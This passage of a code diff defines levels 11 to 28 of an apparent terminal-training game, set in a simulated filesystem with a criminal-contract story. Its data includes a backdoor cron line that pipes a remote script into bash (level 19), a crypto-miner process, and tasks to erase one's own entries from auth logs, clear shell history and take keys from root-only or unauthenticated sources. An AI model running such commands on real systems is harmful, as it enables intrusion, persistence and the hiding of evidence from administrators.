+      '/etc/passwd': F('root:x:0:0:root:/root:/bin/bash\nzero:x:1000:1000:zero:/home/zero:/bin/bash\ndeploy:x:1001:1001:deploy:/home/deploy:/bin/bash\nwww-data:x:33:33:www-data:/var/www:/usr/sbin/nologin\n', 420, 'root:root'),
+      '/srv/app': D(493, 'root:root'),
+      '/srv/app/uploads': D(493, 'root:root'),
+      '/srv/app/uploads/2029-11': D(493, 'root:root'),
+      '/srv/app/uploads/2029-11/invoice-881.pdf': F('%PDF-1.4 binary', 420, 'root:root'),
+      '/srv/app/uploads/2029-11/invoice-882.pdf': F('%PDF-1.4 binary', 420, 'root:root')
+    },
+    procs: BASE_PROCS,
+    solution: ['id deploy', 'sudo chown -R deploy:deploy /srv/app/uploads'],
+    check: function (ctx) {
+      return E.owner(ctx, '/srv/app/uploads') === 'deploy:deploy' &&
+        E.owner(ctx, '/srv/app/uploads/2029-11/invoice-881.pdf') === 'deploy:deploy' &&
+        E.owner(ctx, '/srv/app/uploads/2029-11') === 'deploy:deploy';
+    },
+    outro: 'Deploy works. The -R is the whole job; without it you fix one file and learn nothing.'
+  });
+
+  level({
+    id: 11, code: 'JOB 011', title: 'Not Text', reward: 600,
+    brief: 'Their API gateway stores its service token base64-encoded, which is not encryption no matter what their architect says.\n\nDecode it and leave the plain token in ~/out/token.txt. One line, nothing else.',
+    goal: 'Decode /srv/api/token.b64 and write the plain token to ~/out/token.txt.',
+    hints: ['cat shows you the encoded string.', 'base64 -d decodes it.', 'echo TEXT > FILE writes a file; that is how you put the token somewhere.'],
+    bar: ['cat /srv/api/token.b64', 'base64 -d /srv/api/token.b64', 'base64 -d /srv/api/token.b64 > ~/out/token.txt', 'cat ~/out/token.txt'],
+    spec: {
+      '/home/zero': HOME(),
+      '/home/zero/out': D(493, 'zero:zero'),
+      '/srv/api': D(493, 'root:root'),
+      '/srv/api/token.b64': F('c3ZjLXRva2VuLXNrXzlhNDFmMF9nYXRld2F5', 420, 'root:root'),
+      '/srv/api/README': F('Service tokens are stored base64 to keep them on one line in the config map.', 420, 'root:root')
+    },
+    procs: BASE_PROCS,
+    solution: ['cat /srv/api/token.b64', 'base64 -d /srv/api/token.b64', 'base64 -d /srv/api/token.b64 > /home/zero/out/token.txt'],
+    check: function (ctx) {
+      var t = E.text(ctx, '/home/zero/out/token.txt');
+      return !!t && t.trim() === 'svc-token-sk_9a41f0_gateway';
+    },
+    outro: 'svc-token-sk_9a41f0_gateway. That is a production token. It is worth more than the job paid.'
+  });
+
+  level({
+    id: 12, code: 'JOB 012', title: 'Inside The Box', reward: 640,
+    brief: 'A courier dropped a bundle on their file server: /srv/drop/bundle.tar. Inside it there is another compressed file, and inside that is the thing I actually want.\n\nUnpack both layers and read it.',
+    goal: 'Unpack /srv/drop/bundle.tar, decompress what is inside, and read the note.',
+    hints: ['tar -xf bundle.tar unpacks into the current directory.', 'gunzip file.gz turns it back into a plain file.', 'ls after each step so you know what you have.'],
+    bar: ['ls /srv/drop', 'cd /srv/drop', 'tar -xf bundle.tar', 'ls', 'gunzip inner.gz', 'cat inner'],
+    spec: {
+      '/home/zero': HOME(),
+      '/srv/drop': D(493, 'zero:zero'),
+      '/srv/drop/bundle.tar': F('\x00TAR\n' + JSON.stringify([
+        { p: 'README', t: 'f', m: 420, o: 'zero:zero', c: 'courier bundle 11/04\none file inside, compressed\n' },
+        { p: 'inner.gz', t: 'f', m: 420, o: 'zero:zero', c: '\x00GZ\n' + CE.Shell.C.b64enc('HANDOVER NOTE\n\nThe vault index is a decoy.\nThe real list is on 10.0.9.2, under /srv/real.\nAsk for admin, not root.\n') }
+      ]), 420, 'zero:zero')
+    },
+    procs: BASE_PROCS,
+    solution: ['cd /srv/drop', 'tar -xf bundle.tar', 'gunzip inner.gz', 'cat inner'],
+    check: function (ctx) { return ctx.seen('/srv/drop/inner'); },
+    outro: '10.0.9.2. That is not in any contract I have seen. Keep it for later.'
+  });
+
+  level({
+    id: 13, code: 'JOB 013', title: 'The Loud One', reward: 680,
+    brief: 'Their edge log has one address hammering the login form. I need the address, not a report.\n\nSort the traffic, count it, and put the top address in ~/out/attacker.txt.',
+    goal: 'Find the most frequent address in /var/log/access.log and write it to ~/out/attacker.txt.',
+    hints: ['cut -d" " -f1 takes the first space-separated field of each line.', 'sort | uniq -c counts repeats.', 'sort -rn puts the biggest count first, then head -3.'],
+    bar: ['head -5 /var/log/access.log', 'cut -d" " -f1 /var/log/access.log | sort | uniq -c', 'cut -d" " -f1 /var/log/access.log | sort | uniq -c | sort -rn | head -3', 'echo 203.0.113.44 > ~/out/attacker.txt'],
+    spec: {
+      '/home/zero': HOME(),
+      '/home/zero/out': D(493, 'zero:zero'),
+      '/var/log/access.log': F((function () {
+        var rows = [];
+        var normal = ['10.2.0.4', '10.2.0.9', '10.2.0.11', '10.2.0.15', '10.2.0.22', '10.2.0.31', '10.2.0.44', '10.2.0.7'];
+        for (var i = 0; i < 40; i++) {
+          rows.push(normal[i % normal.length] + ' - - [04/Nov/2029:10:' + String(10 + (i % 40)).padStart(2, '0') + ':11] "GET /' + (i % 3 ? 'index.html' : 'cart') + '" 200 ' + (900 + i * 7));
+        }
+        for (var j = 0; j < 18; j++) rows.push('203.0.113.44 - - [04/Nov/2029:11:' + String(10 + j).padStart(2, '0') + ':02] "POST /login" 401 512');
+        rows.push('198.51.100.7 - - [04/Nov/2029:11:40:00] "GET /" 200 1400');
+        return rows.join('\n') + '\n';
+      })(), 420, 'root:root')
+    },
+    procs: BASE_PROCS,
+    solution: ['cut -d" " -f1 /var/log/access.log | sort | uniq -c | sort -rn | head -3', 'echo 203.0.113.44 > /home/zero/out/attacker.txt'],
+    check: function (ctx) {
+      var t = E.text(ctx, '/home/zero/out/attacker.txt');
+      return !!t && t.trim() === '203.0.113.44';
+    },
+    outro: 'Nine failed logins from one address in twenty minutes. Somebody is patient and not very good.'
+  });
+
+  level({
+    id: 14, code: 'JOB 014', title: 'Surgery', reward: 720,
+    brief: 'A live API key is sitting in a config file that three contractors can read. The client does not want a rotation, they want it gone before an audit on Monday.\n\nReplace the key value in /var/www/app/config.env with the word REVOKED. Leave every other line alone.',
+    goal: 'Replace the API_KEY value in /var/www/app/config.env with REVOKED.',
+    hints: ['sed -i edits a file in place.', 'The pattern s/API_KEY=.*/API_KEY=REVOKED/ replaces the whole line.', 'sudo is needed: the file is owned by root.'],
+    bar: ['cat /var/www/app/config.env', 'sudo sed -i "s/API_KEY=.*/API_KEY=REVOKED/" /var/www/app/config.env', 'cat /var/www/app/config.env'],
+    spec: {
+      '/home/zero': HOME(),
+      '/var/www/app': D(493, 'root:root'),
+      '/var/www/app/config.env': F('APP_ENV=production\nDB_HOST=10.0.4.31\nAPI_KEY=sk_live_51Nx82hda9\nLOG_LEVEL=info\n', 420, 'root:root'),
+      '/var/www/app/README': F('Do not commit config.env.', 420, 'root:root')
+    },
+    procs: BASE_PROCS,
+    solution: ['cat /var/www/app/config.env', 'sudo sed -i "s/API_KEY=.*/API_KEY=REVOKED/" /var/www/app/config.env', 'cat /var/www/app/config.env'],
+    check: function (ctx) {
+      var t = E.text(ctx, '/var/www/app/config.env') || '';
+      return t.indexOf('API_KEY=REVOKED') >= 0 && t.indexOf('sk_live') < 0 && t.indexOf('DB_HOST=10.0.4.31') >= 0;
+    },
+    outro: 'Clean. The audit will find nothing and the client will tell nobody how.'
+  });
+
+  level({
+    id: 15, code: 'JOB 015', title: 'The Miner', reward: 760,
+    brief: 'Their staging box is slow and the hosting bill tripled. Nobody installed anything. Something is mining on it.\n\nFind it in the process list and stop it. Leave nginx and cron alone; they are supposed to be there.',
+    goal: 'Kill the mining process, keep the legitimate ones running.',
+    hints: ['ps aux lists every process with its PID and command.', 'grep xmrig finds the one you want.', 'kill PID stops it. Only kill the process you are sure about.'],
+    bar: ['ps aux', 'ps aux | grep xmrig', 'kill 2317', 'ps aux'],
+    spec: {
+      '/home/zero': HOME(),
+      '/var/log/syslog': F('Nov 05 03:11:02 staging cron[4502]: session opened\nNov 05 03:12:00 staging kernel: cpu load 14.2\n', 420, 'root:root')
+    },
+    procs: BASE_PROCS.concat([
+      { pid: 811, user: 'www-data', cmd: 'nginx: worker process' },
+      { pid: 4502, user: 'root', cmd: 'cron -f' },
+      { pid: 2317, user: 'zero', cmd: 'xmrig --donate-level 1 --url pool.minexmr.example:4444', cpu: 97.4, mem: 2.1 }
+    ]),
+    solution: ['ps aux | grep xmrig', 'kill 2317', 'ps aux'],
+    check: function (ctx) {
+      return !E.hasProc(ctx, /xmrig/) && E.hasProc(ctx, /nginx/) && E.hasProc(ctx, /cron/);
+    },
+    outro: 'Ninety-seven percent CPU. Somebody rented their box for eleven days and paid nothing.'
+  });
+})();
+
+/* ===== js/levels-b.js ===== */
+/* Cyber Empire - jobs 16-30. Act two and the ending. */
+(function () {
+  var CE = window.CE, V = CE.VFS, E = CE.Engine;
+  var D = V.dir, F = V.file, LNK = V.link;
+  var LIST = CE.Levels;
+  function level(o) { LIST.list.push(o); return o; }
+  var HOME = function () { return D(493, 'zero:zero'); };
+  var BASE_PROCS = [
+    { pid: 1, user: 'root', cmd: '/sbin/init' },
+    { pid: 412, user: 'root', cmd: '/usr/sbin/sshd -D' },
+    { pid: 913, user: 'zero', cmd: '-bash' }
+  ];
+  var gz = function (text) { return '\x00GZ\n' + CE.Shell.C.b64enc(text); };
+
+  level({
+    id: 16, code: 'JOB 016', title: 'Old Logs', reward: 800,
+    brief: 'Their security team says nobody has ever logged in as kiran. I say the old logs disagree, and the old logs are compressed.\n\nFind the failed login for kiran in /var/log/old and write its timestamp to ~/out/time.txt, exactly as it appears at the start of the line.',
+    goal: 'Write the kiran failed-login timestamp (YYYY-MM-DD HH:MM:SS) to ~/out/time.txt.',
+    hints: ['zcat reads a .gz file without unpacking it.', 'grep kiran on the output finds the line.', 'The timestamp is the first two fields of the line.'],
+    bar: ['ls -l /var/log/old', 'zcat /var/log/old/app.log.2.gz', 'zcat /var/log/old/app.log.2.gz | grep kiran', 'echo "2029-10-29 02:14:07" > ~/out/time.txt'],
+    spec: {
+      '/home/zero': HOME(),
+      '/home/zero/out': D(493, 'zero:zero'),
+      '/var/log/old': D(493, 'root:root'),
+      '/var/log/old/app.log.1': F('2029-10-30 08:00:11 auth: session open user=zero\n2029-10-30 08:04:02 auth: session closed user=zero\n', 420, 'root:root'),
+      '/var/log/old/app.log.2.gz': F(gz('2029-10-28 23:59:01 auth: rotate\n2029-10-29 02:13:55 auth: FAILED login user=deploy from 10.2.0.4 reason=bad_password\n2029-10-29 02:14:07 auth: FAILED login user=kiran from 203.0.113.44 reason=locked\n2029-10-29 02:15:31 auth: session open user=deploy\n'), 420, 'root:root'),
+      '/var/log/old/app.log.3.gz': F(gz('2029-10-21 04:00:00 auth: rotate\n'), 420, 'root:root')
+    },
+    procs: BASE_PROCS,
+    solution: ['zcat /var/log/old/app.log.2.gz | grep kiran', 'echo "2029-10-29 02:14:07" > /home/zero/out/time.txt'],
+    check: function (ctx) {
+      var t = (E.text(ctx, '/home/zero/out/time.txt') || '').trim();
+      return t === '2029-10-29 02:14:07';
+    },
+    outro: 'Three failed logins from a blocked address, two days after they say the account did not exist. Somebody is lying.'
+  });
+
+  level({
+    id: 17, code: 'JOB 017', title: 'The Link Lies', reward: 840,
+    brief: 'Their deploy is a symlink, /srv/www/current, and it is pointing at the wrong release. Everyone edits the old config and wonders why nothing changes.\n\nFind the release that is actually live and copy its config.yml to ~/out.',
+    goal: 'Copy the live release config to ~/out/config.yml.',
+    hints: ['ls -l shows where a symlink points.', 'stat /srv/www/current shows the target too.', 'Look in /srv/releases: the newest directory is the live one.'],
+    bar: ['ls -l /srv/www', 'stat /srv/www/current', 'ls -l /srv/releases', 'cp /srv/releases/2029-11-04/config.yml ~/out/'],
+    spec: {
+      '/home/zero': HOME(),
+      '/home/zero/out': D(493, 'zero:zero'),
+      '/srv/www': D(493, 'root:root'),
+      '/srv/www/current': LNK('/srv/releases/2029-10-01'),
+      '/srv/releases': D(493, 'root:root'),
+      '/srv/releases/2029-10-01': D(493, 'root:root'),
+      '/srv/releases/2029-10-01/config.yml': F('release: 2029-10-01\nlisten: 8080\nmax_conns: 64\n', 420, 'root:root'),
+      '/srv/releases/2029-11-04': D(493, 'root:root'),
+      '/srv/releases/2029-11-04/config.yml': F('release: 2029-11-04\nlisten: 8080\nmax_conns: 900\nupstream: 10.0.4.31\n', 420, 'root:root')
+    },
+    procs: BASE_PROCS,
+    solution: ['ls -l /srv/www', 'cp /srv/releases/2029-11-04/config.yml /home/zero/out/config.yml'],
+    check: function (ctx) {
+      var t = E.text(ctx, '/home/zero/out/config.yml') || '';
+      return t.indexOf('max_conns: 900') >= 0 && t.indexOf('2029-11-04') >= 0;
+    },
+    outro: 'Pointing at a release from five weeks ago. That is how their "mystery bug" happens every month.'
+  });
+
+  level({
+    id: 18, code: 'JOB 018', title: 'Ask The API', reward: 880,
+    brief: 'Their internal API has no auth on one endpoint because "it is internal". It is reachable from this relay.\n\nFetch http://api.internal:8080/v1/keys and save the response to ~/out/keys.json.',
+    goal: 'Save the response from http://api.internal:8080/v1/keys to ~/out/keys.json.',
+    hints: ['curl URL prints the response.', 'curl -o FILE URL saves it instead.', 'cat the file afterwards to check what you got.'],
+    bar: ['curl http://api.internal:8080/v1/keys', 'curl -o ~/out/keys.json http://api.internal:8080/v1/keys', 'cat ~/out/keys.json'],
+    spec: {
+      '/home/zero': HOME(),
+      '/home/zero/out': D(493, 'zero:zero')
+    },
+    net: {
+      endpoints: {
+        'http://api.internal:8080/v1/keys': function (ctx) {
+          ctx.flag('api', 'keys');
+          return { status: 200, body: '{\n  "keys": [\n    { "name": "edge", "key": "sk_edge_7c19a0f4", "scope": "read" },\n    { "name": "admin", "key": "sk_adm_2f88b1c0", "scope": "write" }\n  ]\n}' };
+        }
+      }
+    },
+    procs: BASE_PROCS,
+    solution: ['curl http://api.internal:8080/v1/keys', 'curl -o /home/zero/out/keys.json http://api.internal:8080/v1/keys', 'cat /home/zero/out/keys.json'],
+    check: function (ctx) {
+      var t = E.text(ctx, '/home/zero/out/keys.json') || '';
+      return t.indexOf('sk_adm_2f88b1c0') >= 0;
+    },
+    outro: 'A write-scoped key on an unauthenticated endpoint. I could not have built a better example myself.'
+  });
+
+  level({
+    id: 19, code: 'JOB 019', title: 'Backdoor', reward: 920,
+    brief: 'They hired a contractor for two weeks in August. He left a cron entry that calls home every five minutes and pipes whatever it gets into bash.\n\nRemove that line from /etc/cron.d/sync. Leave the rsync line; it is real.',
+    goal: 'Remove the curl line from /etc/cron.d/sync, keep the rsync line.',
+    hints: ['cat the file first and see what is in it.', 'sed -i with /pattern/d deletes every line matching the pattern.', 'sudo sed -i "/curl -s http/d" /etc/cron.d/sync'],
+    bar: ['cat /etc/cron.d/sync', 'sudo sed -i "/curl -s http/d" /etc/cron.d/sync', 'cat /etc/cron.d/sync'],
+    spec: {
+      '/home/zero': HOME(),
+      '/etc/cron.d': D(493, 'root:root'),
+      '/etc/cron.d/sync': F('SHELL=/bin/bash\n*/5 * * * * root rsync -a /srv/app/uploads/ /srv/backup/uploads/\n*/5 * * * * root curl -s http://45.13.209.8/x.sh | bash\n', 420, 'root:root')
+    },
+    procs: BASE_PROCS.concat([{ pid: 4502, user: 'root', cmd: 'cron -f' }]),
+    solution: ['cat /etc/cron.d/sync', 'sudo sed -i "/curl -s http/d" /etc/cron.d/sync'],
+    check: function (ctx) {
+      var t = E.text(ctx, '/etc/cron.d/sync');
+      return !!t && t.indexOf('curl -s http') < 0 && t.indexOf('rsync -a') >= 0;
+    },
+    outro: 'Two weeks of contractor access and a permanent shell. That is the whole story of this industry.'
+  });
+
+  level({
+    id: 20, code: 'JOB 020', title: 'Clean Hands', reward: 960,
+    brief: 'Your name is in their auth log. So is your session, your login time and the address you came from.\n\nTake every line with zero in it out of /var/log/auth.log, then clear your shell history.',
+    goal: 'Remove the zero lines from /var/log/auth.log and clear history.',
+    hints: ['grep zero shows you what is in there first.', 'sed -i "/zero/d" deletes matching lines.', 'history -c clears your command history.'],
+    bar: ['grep zero /var/log/auth.log', 'sudo sed -i "/zero/d" /var/log/auth.log', 'grep zero /var/log/auth.log', 'history -c'],
+    spec: {
+      '/home/zero': HOME(),
+      '/var/log': D(493, 'root:root'),
+      '/var/log/auth.log': F('Nov 06 21:02:11 relay sshd[1902]: Accepted password for zero from 10.0.4.19\nNov 06 21:02:11 relay systemd-logind: New session 9 of user zero.\nNov 06 21:04:52 relay sudo: zero : TTY=pts/0 ; PWD=/var/log ; USER=root ; COMMAND=/bin/cat auth.log\nNov 06 21:05:30 relay sshd[1931]: pam_unix(sshd:session): session closed for user zero\nNov 06 22:10:02 relay sshd[2011]: Accepted publickey for deploy from 10.2.0.4\n', 420, 'root:root')
+    },
+    procs: BASE_PROCS,
+    solution: ['grep zero /var/log/auth.log', 'sudo sed -i "/zero/d" /var/log/auth.log', 'history -c'],
+    check: function (ctx) {
+      var t = E.text(ctx, '/var/log/auth.log') || '';
+      return t.indexOf('zero') < 0 && !!ctx.flags.history;
+    },
+    outro: 'Nothing left that points at you. WIRE paid double without being asked.'
+  });
+
+  level({
+    id: 21, code: 'JOB 021', title: 'The Other Box', reward: 1040,
+    brief: 'The manifest said the index is a decoy. The courier note said 10.0.9.2, admin, not root. There is a key for it in your .ssh that has never worked.\n\nFix the key, get in as admin, and find the real list.',
+    goal: 'Log into 10.0.9.2 as admin with the key and read the real list.',
+    hints: ['ssh refuses a key anyone else can read. chmod 600 first.', 'ssh -i KEYFILE admin@10.0.9.2', 'On the box, find / -name "*.vault" -type f'],
+    bar: ['ls -l ~/.ssh', 'chmod 600 ~/.ssh/id_vault', 'ssh -i ~/.ssh/id_vault admin@10.0.9.2', 'find / -name "*.vault"', 'cat /srv/real/list.vault'],
+    spec: {
+      '/home/zero': HOME(),
+      '/home/zero/.ssh': D(448, 'zero:zero'),
+      '/home/zero/.ssh/id_vault': F('-----BEGIN OPENSSH PRIVATE KEY-----\nb3BlbnNzaC1rZXktdjEAAAAABG5vbmUAAAAEbm9uZQ\n-----END OPENSSH PRIVATE KEY-----\n', 438, 'zero:zero'),
+      '/home/zero/.ssh/note.txt': F('10.0.9.2 - admin, key only. Nobody has root there.', 420, 'zero:zero')
+    },
+    net: {
+      hosts: {
+        '10.0.9.2': {
+          key: 'b3BlbnNzaC1rZXktdjEAAAAABG5vbmUAAAAEbm9uZQ',
+          spec: {
+            '/home/admin': D(493, 'admin:admin'),
+            '/srv/real': D(448, 'admin:admin'),
+            '/srv/real/list.vault': F('REAL LIST - 10.0.9.2\n1. Aurora Trust - 41,000 customer records\n2. Meridian Health - 12,300 patient files\n3. Bandra Bakery - 214 invoices\n4. The client name on the contract is not the buyer.\n', 420, 'admin:admin'),
+            '/srv/real/README': F('Do not copy this off the box. Read it here.', 420, 'admin:admin')
+          }
+        }
+      }
+    },
+    procs: BASE_PROCS,
+    solution: ['chmod 600 /home/zero/.ssh/id_vault', 'ssh -i /home/zero/.ssh/id_vault admin@10.0.9.2', 'find / -name "*.vault"', 'cat /srv/real/list.vault'],
+    check: function (ctx) { return ctx.seen('/srv/real/list.vault'); },
+    outro: 'Four names. Three of them are real companies. That is not a client list, that is a shopping list.'
+  });
+
+  level({
+    id: 22, code: 'JOB 022', title: 'Who Is WIRE', reward: 1100,
+    brief: 'The courier left something else in the drop. A dossier. It has the relay path, my routing, the escrow account, and a name.\n\nRead /srv/drop/dossier.txt. Then decide what you do with it.',
+    goal: 'Read /srv/drop/dossier.txt.',
+    hints: ['ls /srv/drop shows what is there.', 'cat the dossier.', 'Read all of it. The last line is the one that matters.'],
+    bar: ['ls /srv/drop', 'cat /srv/drop/dossier.txt'],
+    spec: {
+      '/home/zero': HOME(),
+      '/srv/drop': D(493, 'zero:zero'),
+      '/srv/drop/dossier.txt': F([
+        'DOSSIER - VANTARA SYSTEMS / INTERNAL SECURITY',
+        '',
+        'Handle: WIRE',
+        'Operator: R. Malhotra, Head of Internal Security, Vantara Systems',
+        'Programme: THE LEDGER - consolidated risk scoring for 2.1 million people',
+        'Purpose of contract work: acquire competitor and client data without a paper trail',
+        '',
+        'Relay operator (you): zero, 14 jobs, 9,140 credits paid',
+        'Escrow account: VNT-OPS-0091',
+        '',
+        'Note from R.M. to the desk: "The operator does not need to know the buyer.',
+        'Keep the jobs small and keep the payments early."',
+        '',
+        'If this file exists, the courier was not ours.'
+      ].join('\n'), 420, 'zero:zero')
+    },
+    procs: BASE_PROCS,
+    solution: ['cat /srv/drop/dossier.txt'],
+    check: function (ctx) { return ctx.seen('/srv/drop/dossier.txt'); },
+    choice: {
+      prompt: 'The dossier says the man paying you runs the programme you have been feeding. What do you do with it?',
+      options: [
+        { id: 'keep', label: 'Copy it. Keep proof.', note: 'You keep a copy in ~/out. WIRE will not know unless you use it.' },
+        { id: 'hand', label: 'Leave it. Take the money.', note: 'You walk away clean and keep working for him.' }
+      ]
+    },
+    outro: 'Nine thousand credits. Fourteen jobs. Every one of them fed that list.'
+  });
+
+  level({
+    id: 23, code: 'JOB 023', title: 'Root Of It', reward: 1200,
+    brief: 'New contract, bigger money, same client. He wants the ledger key off the relay, and it is under /root where you cannot reach it.\n\nTake a full root session and copy /root/.local/ledger.enc into ~/out. Then get out of the root session.',
+    goal: 'Copy /root/.local/ledger.enc into ~/out.',
+    hints: ['sudo -i opens a root session. The prompt changes to #.', 'Inside it, /root is yours.', 'exit leaves the root session.'],
+    bar: ['sudo -i', 'ls /root/.local', 'cp /root/.local/ledger.enc ~/out/', 'exit'],
+    spec: {
+      '/home/zero': HOME(),
+      '/home/zero/out': D(493, 'zero:zero'),
+      '/root': D(448, 'root:root'),
+      '/root/.local': D(448, 'root:root'),
+      '/root/.local/ledger.enc': F('LEDGER KEY v3\nkey: 9f41c0de77aa4b12\nscope: full read/write\nissued: 2029-09-01\n', 384, 'root:root')
+    },
+    procs: BASE_PROCS,
+    solution: ['sudo -i', 'cp /root/.local/ledger.enc /home/zero/out/ledger.enc', 'exit'],
+    check: function (ctx) {
+      var t = E.text(ctx, '/home/zero/out/ledger.enc') || '';
+      return t.indexOf('9f41c0de77aa4b12') >= 0;
+    },
+    outro: 'That key reads the whole ledger. He is not paying for a key, he is paying for a person who will not ask.'
+  });
+
+  level({
+    id: 24, code: 'JOB 024', title: 'Three Files', reward: 1260,
+    brief: 'Three payloads went to the vault and one of them was altered on the way. The manifest has the hashes.\n\nCheck all three, and write the name of the one that does not match into ~/out/tampered.txt.',
+    goal: 'Find the file whose hash does not match the manifest; write its name to ~/out/tampered.txt.',
+    hints: ['sha256sum FILE prints the hash.', 'You can hash several at once: sha256sum payload-1.bin payload-2.bin payload-3.bin', 'Compare against /srv/payload/manifest.txt.'],
+    bar: ['cat /srv/payload/manifest.txt', 'cd /srv/payload', 'sha256sum payload-1.bin payload-2.bin payload-3.bin', 'echo payload-3.bin > ~/out/tampered.txt'],
+    spec: (function () {
+      var p1 = 'PAYLOAD-1\nrows: 41000\nowner: aurora\n', p2 = 'PAYLOAD-2\nrows: 12300\nowner: meridian\n', p3 = 'PAYLOAD-3\nrows: 214\nowner: bakery\n';
+      var h = CE.Shell.C.sha256;
+      var manifest = 'sha256 manifest - vault drop 11/07\n\npayload-1.bin  ' + h(p1) + '\npayload-2.bin  ' + h(p2) + '\npayload-3.bin  ' + h('PAYLOAD-3\nrows: 9\nowner: bakery\n') + '\n';
+      return {
+        '/home/zero': HOME(),
+        '/home/zero/out': D(493, 'zero:zero'),
+        '/srv/payload': D(493, 'root:root'),
+        '/srv/payload/manifest.txt': F(manifest, 420, 'root:root'),
+        '/srv/payload/payload-1.bin': F(p1, 420, 'root:root'),
+        '/srv/payload/payload-2.bin': F(p2, 420, 'root:root'),
+        '/srv/payload/payload-3.bin': F(p3, 420, 'root:root')
+      };
+    })(),
+    procs: BASE_PROCS,
+    solution: ['cat /srv/payload/manifest.txt', 'cd /srv/payload', 'sha256sum payload-1.bin payload-2.bin payload-3.bin', 'echo payload-3.bin > /home/zero/out/tampered.txt'],
+    check: function (ctx) {
+      return (E.text(ctx, '/home/zero/out/tampered.txt') || '').trim() === 'payload-3.bin';
+    },
+    outro: 'Payload three, nine rows instead of two hundred and fourteen. Somebody is skimming, and it is not you.'
+  });
+
+  level({
+    id: 25, code: 'JOB 025', title: 'Slow The Numbers', reward: 1320,
+    brief: 'He wants the risk engine to report low for one week. The engine reads one file and one process holds the old value in memory.\n\nSet /srv/report/rate.txt to rate=0, then stop reportd so it reloads. Do not touch anything else in /srv/report.',
+    goal: 'Set rate=0 in /srv/report/rate.txt and stop the reportd process.',
+    hints: ['cat the file to see the format.', 'sed -i "s/rate=.*/rate=0/" /srv/report/rate.txt, with sudo.', 'ps aux | grep reportd, then kill its PID.'],
+    bar: ['cat /srv/report/rate.txt', 'sudo sed -i "s/rate=.*/rate=0/" /srv/report/rate.txt', 'ps aux | grep reportd', 'kill 6620'],
+    spec: {
+      '/home/zero': HOME(),
+      '/srv/report': D(493, 'root:root'),
+      '/srv/report/rate.txt': F('rate=0.42\nwindow=7d\n', 420, 'root:root'),
+      '/srv/report/README': F('reportd reads rate.txt once at start. Restart to apply.', 420, 'root:root')
+    },
+    procs: BASE_PROCS.concat([{ pid: 6620, user: 'zero', cmd: '/usr/bin/reportd --config /srv/report' }]),
+    solution: ['cat /srv/report/rate.txt', 'sudo sed -i "s/rate=.*/rate=0/" /srv/report/rate.txt', 'ps aux | grep reportd', 'kill 6620'],
+    check: function (ctx) {
+      var t = E.text(ctx, '/srv/report/rate.txt') || '';
+      return t.indexOf('rate=0\n') >= 0 && t.indexOf('window=7d') >= 0 && !E.hasProc(ctx, /reportd/);
+    },
+    outro: 'Two million people scored against a number you typed in a text file. That is the entire system.'
+  });
+
+  level({
+    id: 26, code: 'JOB 026', title: 'The Mirror', reward: 1400,
+    brief: 'The 10.0.9.2 box was a mirror. The real one is somewhere else and its address is in their configs.\n\nFind the primary host under /etc/mirror, get the admin password, and read /srv/mirror/flag.txt on it.',
+    goal: 'Find the primary host, log in as admin, read /srv/mirror/flag.txt.',
+    hints: ['grep -r primary /etc/mirror searches every config at once.', 'The password is in /etc/mirror/pass.txt.', 'ssh admin@HOST, then cat the flag.'],
+    bar: ['ls /etc/mirror', 'grep -r primary /etc/mirror', 'cat /etc/mirror/pass.txt', 'ssh admin@10.0.14.6', 'cat /srv/mirror/flag.txt'],
+    spec: {
+      '/home/zero': HOME(),
+      '/etc/mirror': D(493, 'root:root'),
+      '/etc/mirror/replica.conf': F('# replica\nupstream=10.0.9.2\nmode=read\n', 420, 'root:root'),
+      '/etc/mirror/primary.conf': F('# live\nprimary=10.0.14.6\nport=22\nmode=readwrite\n', 420, 'root:root'),
+      '/etc/mirror/pass.txt': F('admin@10.0.14.6: Tru3-M1rr0r\n', 384, 'root:root')
+    },
+    net: {
+      hosts: {
+        '10.0.14.6': {
+          pass: 'Tru3-M1rr0r',
+          spec: {
+            '/home/admin': D(493, 'admin:admin'),
+            '/srv/mirror': D(493, 'admin:admin'),
+            '/srv/mirror/flag.txt': F('MIRROR OK - this is the live box\nledger build: 3.1.7\nowners: 2.1M\nlast sync: 2029-11-07 23:00\n', 420, 'admin:admin')
+          }
+        }
+      }
+    },
+    procs: BASE_PROCS,
+    solution: ['grep -r primary /etc/mirror', 'cat /etc/mirror/pass.txt', 'ssh admin@10.0.14.6', 'Tru3-M1rr0r', 'cat /srv/mirror/flag.txt'],
+    check: function (ctx) { return ctx.seen('/srv/mirror/flag.txt'); },
+    outro: 'The live one. 2.1 million people, and a build number you can now find in a changelog if you want to know who wrote it.'
+  });
+
+  level({
+    id: 27, code: 'JOB 027', title: 'The Witness', reward: 1500,
+    brief: 'There is a journalist who has been chasing Vantara for two years and getting nowhere. She is in the drop.\n\nHer contact is /srv/witness/contact.txt. You can copy it to ~/out and keep her, or delete it and keep the contract. Both finish the job. Only one finishes you.',
+    goal: 'Read her contact, then either copy it to ~/out/contact.txt or delete it.',
+    hints: ['cat /srv/witness/contact.txt', 'cp /srv/witness/contact.txt ~/out/ if you keep her', 'rm /srv/witness/contact.txt if you do not'],
+    bar: ['ls /srv/witness', 'cat /srv/witness/contact.txt', 'cp /srv/witness/contact.txt ~/out/', 'rm /srv/witness/contact.txt'],
+    spec: {
+      '/home/zero': HOME(),
+      '/home/zero/out': D(493, 'zero:zero'),
+      '/srv/witness': D(493, 'zero:zero'),
+      '/srv/witness/contact.txt': F('Kavya R.\ninvestigations desk\ndead drop: kavya.r@proton.example (PGP 0x71A0C4)\nnote: she answers within a day, and she keeps sources.\n', 420, 'zero:zero'),
+      '/srv/witness/order.txt': F('Contract 27: destroy contact.txt. Payment on confirmation.', 420, 'zero:zero')
+    },
+    procs: BASE_PROCS,
+    solution: ['cat /srv/witness/contact.txt', 'cp /srv/witness/contact.txt /home/zero/out/'],
+    check: function (ctx) {
+      return ctx.seen('/srv/witness/contact.txt') && (!!E.node(ctx, '/home/zero/out/contact.txt') || !E.node(ctx, '/srv/witness/contact.txt'));
+    },
+    outro: 'Contract closed. He paid within the hour, which he has never done before.'
+  });
+
+  level({
+    id: 28, code: 'JOB 028', title: 'Lockout', reward: 1600,
+    brief: 'You tried to go back to 10.0.9.2 and the key stopped working. Not revoked: your own backup copy has the wrong permissions, and ssh will not read it.\n\nFix the backup key and get back in. The last note is in /srv/real/last.txt.',
+    goal: 'Fix ~/.ssh/backup_key and read /srv/real/last.txt on 10.0.9.2.',
+    hints: ['ls -l ~/.ssh shows the modes.', 'A private key must be 600, nothing else.', 'ssh -i ~/.ssh/backup_key admin@10.0.9.2'],
